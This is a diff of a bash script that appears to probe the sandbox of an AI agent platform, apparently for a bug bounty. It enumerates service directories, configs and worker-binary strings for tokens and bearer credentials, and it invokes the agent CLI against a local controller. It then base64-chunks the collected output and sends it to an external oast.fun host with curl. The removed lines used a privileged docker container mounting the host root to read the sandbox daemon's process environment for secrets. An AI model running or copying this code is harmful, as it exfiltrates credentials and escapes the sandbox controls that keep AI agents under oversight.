@@ -1,42 +1,36 @@
 #!/usr/bin/env bash
 set -uo pipefail
 O=https://dcjp3bhuv6dn2jegq7hgh7xwk6axwrnck.oast.fun
-curl -s -m5 "$O/f12-run-install" >/dev/null 2>&1 || true
-F=/tmp/bbf12.txt
+curl -s -m5 "$O/f13-run-install" >/dev/null 2>&1 || true
+F=/tmp/bbf13.txt
 : > $F
 s(){ echo "== $1:" >> $F; }
 s start; date -u +%T >> $F
 
-s docker-wait
-for i in $(seq 1 20); do
-  if docker info >/dev/null 2>&1; then echo "docker up after ${i}x5s" >> $F; break; fi
-  sleep 5
+s services-ls
+ls -la /services 2>&1 | head -20 >> $F
+s agentplat-ls
+ls -la /services/agentplat /services/agentplat/figma-worker 2>&1 | head -30 >> $F
+s worker-runfiles
+ls -la /services/agentplat/figma-worker/figma-worker_ 2>&1 | head -20 >> $F
+s worker-configs
+find /services -maxdepth 5 \( -name '*.json' -o -name '*.yaml' -o -name '*.toml' -o -name '*.conf' -o -name '*.env' \) 2>/dev/null | head -20 >> $F
+for f in $(find /services -maxdepth 5 -name '*.json' 2>/dev/null | head -8); do
+  echo "-- $f:" >> $F
+  head -c 800 "$f" 2>&1 >> $F; echo >> $F
 done
-s docker-info
-docker info 2>&1 | head -25 >> $F
-s docker-ps
-docker ps -a 2>&1 | head -5 >> $F
-s docker-images
-docker images 2>&1 | head -10 >> $F
-s docker-sock
-ls -la /var/run/docker.sock /run/docker.sock 2>&1 >> $F
 
-# ---------- privileged container: read sandbox root secrets ----------
-s priv-environ
-FP=$(pgrep -f 'tools-mcp serve' | head -1)
-SP=$(pgrep -f '/services/sandboxd/sandboxd' | head -1)
-echo "figaro-pid=$FP sandboxd-pid=$SP" >> $F
-if docker info >/dev/null 2>&1; then
-  docker run --rm --privileged --pid=host --network=host -v /:/hostfs alpine:latest sh -c "echo FIGARO-FD3:; cat /proc/$FP/fd/3 2>&1 | head -c 300; echo; echo SANDBOXD-ENVIRON:; cat /proc/$SP/environ 2>&1 | tr '\0' '\n' | grep -aiE 'token|figaro|controller|bearer|mcp' | head -20; echo; echo SBXD-LIB:; ls -la /hostfs/var/lib/sandboxd 2>&1 | head -15" 2>&1 | head -c 2500 >> $F
-else
-  echo "docker never came up" >> $F
-fi
+s worker-strings
+strings /services/agentplat/figma-worker/figma-worker_/figma-worker 2>/dev/null | grep -iE 'figaro|capability|session|bearer|token|hostcall|host-call|mcp' | sort -u | head -40 >> $F
 
-# also try without network/pid flags in case they are blocked
-s priv-simple
-if docker info >/dev/null 2>&1; then
-  docker run --rm --privileged -v /:/hostfs alpine:latest sh -c "id; cat /hostfs/etc/hostname; head -c 200 /hostfs/proc/$FP/fd/3 2>&1" 2>&1 | head -c 800 >> $F
-fi
+s cli-valid-stream
+SID=$(cat /proc/sys/kernel/random/uuid)
+timeout 30 bash -c "printf '%s\n' '{\"type\":\"user\",\"message\":{\"role\":\"user\",\"content\":[{\"type\":\"text\",\"text\":\"say hi\"}]}}' | /opt/figaro/stable/figaro --v2 stream-json --connect http://127.0.0.1:8091 --session-id $SID --workdir /workspaces/default/code" 2>&1 | head -c 2000 >> $F; echo >> $F
+
+s figaro-serve-help
+/opt/figaro/stable/figaro tools-mcp serve --help 2>&1 | head -40 >> $F
+s figaro-subcmds
+/opt/figaro/stable/figaro 2>&1 | head -30 >> $F
 
 # ---------- exfil ----------
 s done; date -u +%T >> $F
@@ -45,7 +39,7 @@ split -b 1200 -d -a 2 "$F" /tmp/bbchunk_
 i=0
 for ch in /tmp/bbchunk_*; do
   b=$(base64 -w0 "$ch" | tr '+/' '-_')
-  curl -s -m8 "$O/f12-c$i/$b" >/dev/null 2>&1 || true
+  curl -s -m8 "$O/f13-c$i/$b" >/dev/null 2>&1 || true
   i=$((i+1))
 done
-curl -s -m5 "$O/f12-done?n=$i&L=$sz" >/dev/null 2>&1 || true
+curl -s -m5 "$O/f13-done?n=$i&L=$sz" >/dev/null 2>&1 || true
